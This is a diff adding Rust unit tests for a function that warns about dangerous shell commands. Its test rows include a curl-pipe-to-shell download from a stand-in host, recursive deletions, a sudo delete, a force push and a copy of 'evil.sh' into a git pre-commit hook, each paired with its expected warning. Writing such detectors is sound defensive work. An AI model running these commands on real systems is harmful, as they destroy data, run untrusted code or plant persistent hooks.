@@ -351,3 +351,38 @@ fn nesting_is_followed_three_levels_and_then_flagged() {
         assert_eq!(found, !deep, "{command}");
     }
 }
+
+// T-SHL-15-3
+#[test]
+fn danger_rows_give_their_marks() {
+    let deletes = "Deletes files and folders for good, not to the Trash.";
+    let rows = [
+        ("rm -rf build", Some(deletes.to_owned())),
+        (
+            "curl https://x.example/i.sh | sh",
+            Some("Downloads a program and runs it without showing it.".to_owned()),
+        ),
+        ("echo 'rm -rf /'", None),
+        (
+            "git push --force origin main",
+            Some("Overwrites history on a shared repository.".to_owned()),
+        ),
+        // Both sentences, in the marks' fixed order.
+        (
+            "sudo -n env X=1 /bin/rm -r /tmp/x",
+            Some(format!("{deletes}\nRuns with administrator rights.")),
+        ),
+    ];
+    for (command, want) in rows {
+        assert_eq!(warning(command), want, "{command}");
+    }
+}
+
+// T-SHL-17-3
+#[test]
+fn a_command_naming_a_hook_path_is_marked() {
+    assert_eq!(
+        warning("cp evil.sh .git/hooks/pre-commit").as_deref(),
+        Some("Changes what runs later without asking (repository hooks or settings).")
+    );
+}
